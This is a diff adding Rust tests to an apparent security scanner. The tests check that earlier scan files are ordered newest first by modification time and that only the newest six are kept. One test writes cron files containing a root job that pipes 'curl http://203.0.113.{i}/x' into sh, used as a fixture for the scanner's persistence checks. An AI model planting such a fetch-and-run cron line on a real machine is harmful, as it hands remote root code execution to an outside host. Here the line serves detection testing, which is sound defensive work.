@@ -1022,3 +1022,72 @@ mod approvals_after_a_partial_scan {
         assert_eq!(fs::metadata(&earlier).expect("meta").permissions().mode() & 0o777, 0o700);
     }
 }
+
+mod the_earlier_scans_are_kept_in_the_order_they_happened {
+    use scanner::helper::{earlier_scans, newest_first};
+    use std::fs;
+    use std::time::{Duration, UNIX_EPOCH};
+
+    fn file_at(dir: &std::path::Path, name: &str, seconds: u64) -> std::path::PathBuf {
+        let path = dir.join(name);
+        fs::write(&path, "{}").expect("write");
+        fs::File::options()
+            .write(true)
+            .open(&path)
+            .expect("open")
+            .set_modified(UNIX_EPOCH + Duration::from_secs(seconds))
+            .expect("time");
+        path
+    }
+
+    #[test]
+    fn by_when_they_were_written_not_by_what_their_names_sort_as() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        // names as the old version made them: local time, `-1` for a name taken, and an hour that came twice
+        // when the summer time ended (02:30 twice): the later scan has the name that sorts first
+        let oldest = file_at(dir.path(), "20261025-023000.json", 100);
+        let collided_later = file_at(dir.path(), "20261025-023000-1.json", 200);
+        let hour_again = file_at(dir.path(), "20261025-013000.json", 300);
+        let newest = file_at(dir.path(), "20261024-235959.json", 400);
+        let order = newest_first(vec![oldest.clone(), collided_later.clone(), hour_again.clone(), newest.clone()]);
+        assert_eq!(order, vec![newest, hour_again, collided_later, oldest]);
+    }
+
+    #[test]
+    fn equal_times_are_told_apart_by_the_fixed_width_count_in_the_name() {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let a = file_at(dir.path(), "00000000000000000001-0000.json", 50);
+        let b = file_at(dir.path(), "00000000000000000001-0001.json", 50);
+        let c = file_at(dir.path(), "00000000000000000001-0010.json", 50);
+        assert_eq!(newest_first(vec![a.clone(), c.clone(), b.clone()]), vec![c, b, a]);
+    }
+
+    #[test]
+    fn the_newest_are_the_ones_that_are_kept_when_there_are_too_many() {
+        use scanner::helper::{handle, Mode, Request};
+        let dir = tempfile::tempdir().expect("tempdir");
+        let places = super::places(dir.path());
+        // nine scans, each told apart by a finding that only it has: a file that only it has
+        for i in 0..9 {
+            let path = places.root.path(format!("/etc/cron.d/job{i}"));
+            fs::create_dir_all(path.parent().expect("folder")).expect("mkdir");
+            fs::write(path, format!("* * * * * root curl http://203.0.113.{i}/x | sh\n")).expect("write");
+            let request = Request::Scan {
+                modules: vec!["persistence".into()],
+                tools: vec![],
+                deep_pid_scan: false,
+                baseline: None,
+            };
+            assert!(handle(&request, Mode::Read, Some(1000), &places).ok);
+        }
+        let kept = earlier_scans(&places.last_scan);
+        assert_eq!(kept.len(), 6);
+        // the last scan (job8) is the newest; the earlier ones are job7 down to job2
+        let jobs = |p: &std::path::PathBuf| fs::read_to_string(p).expect("read").matches("/etc/cron.d/job").count();
+        let counts: Vec<usize> = kept.iter().map(jobs).collect();
+        assert!(counts.windows(2).all(|w| w[0] >= w[1]), "newest first: {counts:?}");
+        assert!(counts[0] > counts[5], "{counts:?}");
+        let oldest_kept = jobs(&kept[5]);
+        assert!(oldest_kept >= 2, "the two oldest scans were the ones that went: {counts:?}");
+    }
+}
